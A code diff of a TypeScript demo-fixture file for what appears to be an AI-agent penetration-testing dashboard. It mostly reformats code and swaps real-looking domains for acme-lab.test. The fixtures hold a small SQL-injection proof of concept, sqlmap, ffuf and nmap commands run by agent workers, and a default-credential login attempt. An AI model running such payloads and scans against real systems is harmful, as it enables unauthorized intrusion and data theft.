-      get summary() { return swt("interface.m2736"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); },
+      get summary() {
+        return swt("interface.m2736");
+      },
+      set summary(value: string) {
+        Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+      },
     },
     {
       seq: 2,
       worker: "mainagent",
       ts: T("2026-07-25T15:45:05Z"),
       kind: "thinking",
-      get summary() { return swt("interface.m2737"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); },
+      get summary() {
+        return swt("interface.m2737");
+      },
+      set summary(value: string) {
+        Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+      },
     },
     {
       seq: 3,
       worker: "mainagent",
       ts: T("2026-07-25T15:45:10Z"),
       kind: "text",
-      get summary() { return swt("interface.m2738"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); },
+      get summary() {
+        return swt("interface.m2738");
+      },
+      set summary(value: string) {
+        Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+      },
     },
     {
       seq: 4,
       worker: "user",
       ts: T("2026-07-25T21:05:00Z"),
       kind: "user",
-      get summary() { return swt("interface.m2739"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); },
+      get summary() {
+        return swt("interface.m2739");
+      },
+      set summary(value: string) {
+        Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+      },
     },
     {
       seq: 5,
@@ -4044,42 +5824,72 @@ export const conversationMessages: Record<number, Activity[]> = {
       tool: "bash",
       tool_use_id: "c31",
       summary: "200",
-      get detail() { return swt("interface.m2740"); },
-    set detail(value: string) { Object.defineProperty(this, "detail", { value, writable: true, enumerable: true, configurable: true }); },
+      get detail() {
+        return swt("interface.m2740");
+      },
+      set detail(value: string) {
+        Object.defineProperty(this, "detail", { value, writable: true, enumerable: true, configurable: true });
+      },
     },
     {
       seq: 7,
       worker: "mainagent",
       ts: T("2026-07-25T21:05:20Z"),
       kind: "text",
-      get summary() { return swt("interface.m2741"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); },
+      get summary() {
+        return swt("interface.m2741");
+      },
+      set summary(value: string) {
+        Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+      },
     },
     {
       seq: 8,
       worker: "user",
       ts: T("2026-07-25T23:25:00Z"),
       kind: "user",
-      get summary() { return swt("interface.m2742"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); },
+      get summary() {
+        return swt("interface.m2742");
+      },
+      set summary(value: string) {
+        Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+      },
     },
     {
       seq: 9,
       worker: "mainagent",
       ts: T("2026-07-25T23:25:10Z"),
       kind: "text",
-      get summary() { return swt("interface.m2743"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); },
+      get summary() {
+        return swt("interface.m2743");
+      },
+      set summary(value: string) {
+        Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+      },
     },
-    { seq: 10, worker: "user", ts: T("2026-07-26T00:22:00Z"), kind: "user", get summary() { return swt("interface.m2744"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); } },
+    {
+      seq: 10,
+      worker: "user",
+      ts: T("2026-07-26T00:22:00Z"),
+      kind: "user",
+      get summary() {
+        return swt("interface.m2744");
+      },
+      set summary(value: string) {
+        Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+      },
+    },
     {
       seq: 11,
       worker: "mainagent",
       ts: T("2026-07-26T00:22:12Z"),
       kind: "text",
-      get summary() { return swt("interface.m2745"); },
-    set summary(value: string) { Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true }); },
+      get summary() {
+        return swt("interface.m2745");
+      },
+      set summary(value: string) {
+        Object.defineProperty(this, "summary", { value, writable: true, enumerable: true, configurable: true });
+      },
     },
   ],
 };
@@ -4106,76 +5916,80 @@ export const coverageGraph = {
     {
       key: "a:1",
       kind: "root_domain",
-      label: "acme.com",
+      label: "acme-lab.test",
       tested: false,
       in_scope: false,
       asset_id: 1,
-      domain: "acme.com",
+      domain: "acme-lab.test",
       company_id: 1,
     },
     {
       key: "a:2",
       kind: "subdomain",
-      label: "www.acme.com",
+      label: "www.acme-lab.test",
       tested: true,
       in_scope: true,
       asset_id: 2,
-      domain: "www.acme.com",
-      root_domain: "acme.com",
+      domain: "www.acme-lab.test",
+      root_domain: "acme-lab.test",
     },
     {
       key: "a:3",
       kind: "subdomain",
-      label: "api.acme.com",
+      label: "api.acme-lab.test",
       tested: true,
       in_scope: true,
       asset_id: 3,
-      domain: "api.acme.com",
-      root_domain: "acme.com",
+      domain: "api.acme-lab.test",
+      root_domain: "acme-lab.test",
     },
     {
       key: "a:4",
       kind: "subdomain",
-      label: "admin.acme.com",
+      label: "admin.acme-lab.test",
       tested: false,
       in_scope: true,
       asset_id: 4,
-      domain: "admin.acme.com",
-      root_domain: "acme.com",
+      domain: "admin.acme-lab.test",
+      root_domain: "acme-lab.test",
     },
     {
       key: "a:5",
       kind: "service",
-      label: "www.acme.com",
+      label: "www.acme-lab.test",
       tested: true,
       in_scope: true,
       asset_id: 5,
-      domain: "www.acme.com",
-      url: "https://www.acme.com",
+      domain: "www.acme-lab.test",
+      url: "https://www.acme-lab.test",
       port: 443,
-      get page_title() { return swt("interface.m2746"); },
-    set page_title(value: string) { Object.defineProperty(this, "page_title", { value, writable: true, enumerable: true, configurable: true }); },
+      get page_title() {
+        return swt("interface.m2746");
+      },
+      set page_title(value: string) {
+        Object.defineProperty(this, "page_title", { value, writable: true, enumerable: true, configurable: true });
+      },
       status_code: 200,
     },
     {
       key: "a:6",
       kind: "endpoint",
-      label: "https://www.acme.com/search",
+      label: "https://www.acme-lab.test/search",
       tested: true,
       in_scope: true,
       asset_id: 6,
-      url: "https://www.acme.com/search?q=",
-      domain: "www.acme.com",
+      url: "https://www.acme-lab.test/search?q=",
+      domain: "www.acme-lab.test",
     },
     {
       key: "a:7",
       kind: "service",
-      label: "api.acme.com",
+      label: "api.acme-lab.test",
       tested: true,
       in_scope: true,
       asset_id: 7,
-      domain: "api.acme.com",
-      url: "https://api.acme.com",
+      domain: "api.acme-lab.test",
+      url: "https://api.acme-lab.test",
       port: 443,
       page_title: "API Gateway",
       status_code: 401,
@@ -4183,35 +5997,39 @@ export const coverageGraph = {
     {
       key: "a:8",
       kind: "endpoint",
-      label: "https://api.acme.com/v1/orders",
+      label: "https://api.acme-lab.test/v1/orders",
       tested: false,
       in_scope: true,
       asset_id: 8,
-      url: "https://api.acme.com/v1/orders?id=",
-      domain: "api.acme.com",
+      url: "https://api.acme-lab.test/v1/orders?id=",
+      domain: "api.acme-lab.test",
     },
     {
       key: "a:9",
       kind: "service",
-      label: "admin.acme.com",
+      label: "admin.acme-lab.test",
       tested: false,
       in_scope: true,
       asset_id: 9,
-      domain: "admin.acme.com",
-      url: "https://admin.acme.com",
+      domain: "admin.acme-lab.test",
+      url: "https://admin.acme-lab.test",
       port: 443,
-      get page_title() { return swt("interface.m2747"); },
-    set page_title(value: string) { Object.defineProperty(this, "page_title", { value, writable: true, enumerable: true, configurable: true }); },
+      get page_title() {
+        return swt("interface.m2747");
+      },
+      set page_title(value: string) {
+        Object.defineProperty(this, "page_title", { value, writable: true, enumerable: true, configurable: true });
+      },
       status_code: 200,
     },
     {
       key: "a:10",
       kind: "ip",
-      label: "203.0.113.10",
+      label: "10.20.0.10",
       tested: true,
       in_scope: true,
       asset_id: 10,
-      ip: "203.0.113.10",
+      ip: "10.20.0.10",
       company_id: 1,
     },
   ],
@@ -4269,13 +6087,22 @@ const WS_TREE: Record<string, { name: string; dir: boolean; size: number; conten
       name: "notes.md",
       dir: false,
       size: 96,
-      get content() { return swt("interface.m2752"); },
-    set content(value: string) { Object.defineProperty(this, "content", { value, writable: true, enumerable: true, configurable: true }); },
+      get content() {
+        return swt("interface.m2752");
+      },
+      set content(value: string) {
+        Object.defineProperty(this, "content", { value, writable: true, enumerable: true, configurable: true });
+      },
     },
   ],
   "t-001": [
     { name: "i12", dir: true, size: 0 },
-    { name: "recon.txt", dir: false, size: 64, content: "acme.com\nwww.acme.com\napi.acme.com\nadmin.acme.com\n" },
+    {
+      name: "recon.txt",
+      dir: false,
+      size: 64,
+      content: "acme-lab.test\nwww.acme-lab.test\napi.acme-lab.test\nadmin.acme-lab.test\n",
+    },
   ],
   "t-001/i12": [
     {
@@ -4283,19 +6110,32 @@ const WS_TREE: Record<string, { name: string; dir: boolean; size: number; conten
       dir: false,
       size: 220,
       content:
-        "#!/usr/bin/env python3\n# (demo) SQLi PoC — www.acme.com/search?q=\nimport requests\n\nr = requests.get('https://www.acme.com/search', params={'q': \"1' OR '1'='1\"})\nprint(r.status_code, len(r.text))\n",
+        "#!/usr/bin/env python3\n# (demo) SQLi PoC — www.acme-lab.test/search?q=\nimport requests\n\nr = requests.get('https://www.acme-lab.test/search', params={'q': \"1' OR '1'='1\"})\nprint(r.status_code, len(r.text))\n",
     },
     {
       name: "response.html",
       dir: false,
       size: 180,
-      get content() { return swt("interface.m2753"); },
-    set content(value: string) { Object.defineProperty(this, "content", { value, writable: true, enumerable: true, configurable: true }); },
+      get content() {
+        return swt("interface.m2753");
+      },
+      set content(value: string) {
+        Object.defineProperty(this, "content", { value, writable: true, enumerable: true, configurable: true });
+      },
     },
   ],
   transcripts: [
-    { name: "exp1-worker-i12.jsonl", dir: false, size: 512, get content() { return swt("interface.m2754"); },
-    set content(value: string) { Object.defineProperty(this, "content", { value, writable: true, enumerable: true, configurable: true }); } },
+    {
+      name: "exp1-worker-i12.jsonl",
+      dir: false,
+      size: 512,
+      get content() {
+        return swt("interface.m2754");
+      },
+      set content(value: string) {
+        Object.defineProperty(this, "content", { value, writable: true, enumerable: true, configurable: true });
+      },
+    },
   ],
 };
 
@@ -4333,51 +6173,55 @@ export const commandRecords = [
     exploration_id: 1,
     worker: "worker-1",
     tool: "bash",
-    command: JSON.stringify({ command: "curl -s 'https://www.acme.com/search?q=test'" }),
-    get output() { return swt("interface.m2755"); },
-    set output(value: string) { Object.defineProperty(this, "output", { value, writable: true, enumerable: true, configurable: true }); },
+    command: JSON.stringify({ command: "curl -s 'https://www.acme-lab.test/search?q=test'" }),
+    get output() {
+      return swt("interface.m2755");
+    },
+    set output(value: string) {
+      Object.defineProperty(this, "output", { value, writable: true, enumerable: true, configurable: true });
+    },
     is_error: false,
-    created_at: T("2026-08-09T02:10:00Z"),
+    created_at: T("2026-07-26T02:10:00Z"),
   },
   {
     id: 2,
     exploration_id: 1,
     worker: "worker-1",
     tool: "bash",
-    command: JSON.stringify({ command: "sqlmap -u 'https://www.acme.com/search?q=1' --batch --dbs" }),
-    output: "[*] available databases [2]:\n[*] acme_prod\n[*] information_schema\nback-end DBMS: MySQL >= 5.7",
+    command: JSON.stringify({ command: "sqlmap -u 'https://www.acme-lab.test/search?q=1' --batch --dbs" }),
+    output: "[*] available databases [2]:\n[*] acme_labdb\n[*] information_schema\nback-end DBMS: Microsoft SQL Server",
     is_error: false,
-    created_at: T("2026-08-09T02:12:30Z"),
+    created_at: T("2026-07-26T02:12:30Z"),
   },
   {
     id: 3,
     exploration_id: 1,
     worker: "worker-2",
     tool: "bash",
-    command: JSON.stringify({ command: "ffuf -u https://api.acme.com/FUZZ -w common.txt -mc 200,401,403" }),
+    command: JSON.stringify({ command: "ffuf -u https://api.acme-lab.test/FUZZ -w common.txt -mc 200,401,403" }),
     output: "v1       [Status: 200]\nhealth   [Status: 200]\norders   [Status: 401]\nadmin    [Status: 403]",
     is_error: false,
-    created_at: T("2026-08-09T02:15:00Z"),
+    created_at: T("2026-07-26T02:15:00Z"),
   },
   {
     id: 4,
     exploration_id: 1,
     worker: "worker-2",
     tool: "bash",
-    command: JSON.stringify({ command: "nmap -sV -p- 203.0.113.10" }),
+    command: JSON.stringify({ command: "nmap -sV -p- 10.20.0.10" }),
     output: "PORT    STATE SERVICE VERSION\n22/tcp  open  ssh     OpenSSH 8.9\n443/tcp open  https   nginx 1.24",
     is_error: false,
-    created_at: T("2026-08-09T02:18:00Z"),
+    created_at: T("2026-07-26T02:18:00Z"),
   },
   {
     id: 5,
     exploration_id: 1,
     worker: "worker-1",
     tool: "bash",
-    command: JSON.stringify({ command: "curl -s https://admin.acme.com/login --data 'user=admin&pass=admin123'" }),
+    command: JSON.stringify({ command: "curl -s https://admin.acme-lab.test/login --data 'user=admin&pass=admin123'" }),
     output: "curl: (28) Operation timed out after 10000 ms",
     is_error: true,
-    created_at: T("2026-08-09T02:20:00Z"),
+    created_at: T("2026-07-26T02:20:00Z"),
   },
 ];
 
@@ -4387,8 +6231,12 @@ export const llmRecords = [
     id: 1,
     ts: T("2026-08-09T02:10:02Z"),
     model: "claude-opus-4-8",
-    get profile_name() { return swt("interface.m0077"); },
-    set profile_name(value: string) { Object.defineProperty(this, "profile_name", { value, writable: true, enumerable: true, configurable: true }); },
+    get profile_name() {
+      return swt("interface.m0077");
+    },
+    set profile_name(value: string) {
+      Object.defineProperty(this, "profile_name", { value, writable: true, enumerable: true, configurable: true });
+    },
     session_id: "exp1-worker-i12",
     task_id: "t-001",
     worker: "worker-1",
@@ -4403,8 +6251,12 @@ export const llmRecords = [
     id: 2,
     ts: T("2026-08-09T02:11:40Z"),
     model: "claude-opus-4-8",
-    get profile_name() { return swt("interface.m0077"); },
-    set profile_name(value: string) { Object.defineProperty(this, "profile_name", { value, writable: true, enumerable: true, configurable: true }); },
+    get profile_name() {
+      return swt("interface.m0077");
+    },
+    set profile_name(value: string) {
+      Object.defineProperty(this, "profile_name", { value, writable: true, enumerable: true, configurable: true });
+    },
     session_id: "exp1-planner",
     task_id: "t-001",
     worker: "planner",
@@ -4419,8 +6271,12 @@ export const llmRecords = [
     id: 3,
     ts: T("2026-08-09T02:15:20Z"),
     model: "claude-opus-4-8",
-    get profile_name() { return swt("interface.m0077"); },
-    set profile_name(value: string) { Object.defineProperty(this, "profile_name", { value, writable: true, enumerable: true, configurable: true }); },
+    get profile_name() {
+      return swt("interface.m0077");
+    },
+    set profile_name(value: string) {
+      Object.defineProperty(this, "profile_name", { value, writable: true, enumerable: true, configurable: true });
+    },
     session_id: "exp1-worker-i18",
     task_id: "t-001",
     worker: "worker-2",
@@ -4435,8 +6291,12 @@ export const llmRecords = [
     id: 4,
     ts: T("2026-08-09T02:16:05Z"),
     model: "claude-opus-4-8",
-    get profile_name() { return swt("interface.m0077"); },
-    set profile_name(value: string) { Object.defineProperty(this, "profile_name", { value, writable: true, enumerable: true, configurable: true }); },
+    get profile_name() {
+      return swt("interface.m0077");
+    },
+    set profile_name(value: string) {
+      Object.defineProperty(this, "profile_name", { value, writable: true, enumerable: true, configurable: true });
+    },
     session_id: "exp1-worker-i18",
     task_id: "t-001",
     worker: "worker-2",
@@ -4446,8 +6306,12 @@ export const llmRecords = [
     cache_read: 5200,
     cache_write: 0,
     status: "error",
-    get error() { return swt("interface.m2756"); },
-    set error(value: string) { Object.defineProperty(this, "error", { value, writable: true, enumerable: true, configurable: true }); },
+    get error() {
+      return swt("interface.m2756");
+    },
+    set error(value: string) {
+      Object.defineProperty(this, "error", { value, writable: true, enumerable: true, configurable: true });
+    },
   },
 ];
 
@@ -4475,7 +6339,7 @@ export function llmRecordDetail(id: number, records = llmRecords) {
         stop_reason: item.status === "error" ? "error" : "tool_use",
         content: [
           { type: "text", text: swt("interface.m2759") },
-          { type: "tool_use", name: "bash", input: { command: "curl -s 'https://www.acme.com/search?q=1%27'" } },
+          { type: "tool_use", name: "bash", input: { command: "curl -s 'https://www.acme-lab.test/search?q=1%27'" } },
         ],
         usage: { input_tokens: item.input_tokens, output_tokens: item.output_tokens },
       },
@@ -4487,9 +6351,7 @@ export function llmRecordDetail(id: number, records = llmRecords) {
       model: item.model,
       max_tokens: 8192,
       stream: true,
-      system: [
-        { type: "text", text: swt("interface.m2757"), cache_control: { type: "ephemeral" } },
-      ],
+      system: [{ type: "text", text: swt("interface.m2757"), cache_control: { type: "ephemeral" } }],
       messages: [{ role: "user", content: swt("interface.m2758") }],
       tools: [
         {
@@ -4511,7 +6373,7 @@ export function llmRecordDetail(id: number, records = llmRecords) {
       `data: {"type":"content_block_start","index":1,"content_block":{"type":"tool_use","id":"toolu_01mock","name":"bash"}}`,
       ``,
       `event: content_block_delta`,
-      `data: {"type":"content_block_delta","index":1,"delta":{"type":"input_json_delta","partial_json":"{\\"command\\":\\"curl -s 'https://www.acme.com/search?q=1%27'\\"}"}}`,
+      `data: {"type":"content_block_delta","index":1,"delta":{"type":"input_json_delta","partial_json":"{\\"command\\":\\"curl -s 'https://www.acme-lab.test/search?q=1%27'\\"}"}}`,
       ``,
       `event: message_delta`,
       `data: {"type":"message_delta","delta":{"stop_reason":"tool_use"},"usage":{"output_tokens":${item.output_tokens}}}`,
@@ -4524,4 +6386,53 @@ export function llmRecordDetail(id: number, records = llmRecords) {
 }
 
 // Prepare only authored initial fixtures; editable runtime values are never rescanned.
-for (const fixture of [ACTIVE_TASK, tasks, taskCategories, taskTemplates, getTask, companies, assets, assetCounts, findings, explorationGraph, intents, frontier, activity, tokenWorkers, tokenSessions, tokenTotal, dailyTokens, convTokens, traffic, trafficHosts, trafficDetail, audit, llmProfiles, llmConfig, agents, mcpServers, mcpToolsById, skills, skillCalls, missingSkills, tools, settings, llmPool, interceptRules, interceptPending, interceptHistory, interceptDetails, conversations, conversationMessages, coverage, coverageGraph, commandRecords, llmRecords, llmTasks]) prepareDemoFixture(fixture);
+for (const fixture of [
+  ACTIVE_TASK,
+  tasks,
+  taskCategories,
+  taskTemplates,
+  getTask,
+  companies,
+  assets,
+  assetCounts,
+  findings,
+  explorationGraph,
+  intents,
+  frontier,
+  activity,
+  tokenWorkers,
+  tokenSessions,
+  tokenTotal,
+  dailyTokens,
+  convTokens,
+  traffic,
+  trafficHosts,
+  trafficDetail,
+  audit,
+  llmProfiles,
+  llmConfig,
+  agents,
+  mcpServers,
+  mcpToolsById,
+  skills,
+  skillCalls,
+  missingSkills,
+  tools,
+  settings,
+  llmPool,
+  interceptRules,
+  interceptPending,
+  interceptHistory,
+  interceptDetails,
+  conversations,
+  conversationMessages,
+  coverage,
+  coverageGraph,
+  taskGoals,
+  taskConstraints,
+  taskAssetRules,
+  commandRecords,
+  llmRecords,
+  llmTasks,
+])
+  prepareDemoFixture(fixture);
